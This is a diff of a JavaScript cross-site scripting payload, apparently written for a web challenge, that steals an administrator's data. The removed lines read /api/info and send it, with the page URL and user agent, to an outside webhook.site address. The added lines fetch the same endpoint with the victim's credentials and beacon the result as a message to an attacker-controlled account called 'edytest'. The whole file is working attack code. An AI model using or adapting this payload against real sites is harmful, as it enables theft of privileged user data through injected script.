@@ -1,20 +1,25 @@
-(() => {
-  let data = "";
+(async () => {
+  let data = "XSS_ADMIN_ERROR";
 
   try {
-    const request = new XMLHttpRequest();
-    request.open("GET", "/api/info", false);
-    request.send();
+    const response = await fetch("/api/info", {
+      credentials: "include",
+      cache: "no-store"
+    });
 
-    data =
-      "INFO=" + request.responseText +
-      "\nURL=" + location.href +
-      "\nUSER_AGENT=" + navigator.userAgent;
+    data = "ADMIN_INFO=" + await response.text();
   } catch (error) {
-    data = "ERROR=" + error;
+    data = "ADMIN_ERROR=" + error;
   }
 
-  location.href =
-    "https://webhook.site/2127f362-af9e-4eaf-8f8c-94bd3ca7cab8?data=" +
-    encodeURIComponent(data);
+  const body = JSON.stringify({
+    to: "edytest",
+    message: data,
+    url: ""
+  });
+
+  navigator.sendBeacon(
+    "/api/messages",
+    new Blob([body], { type: "application/json" })
+  );
 })();
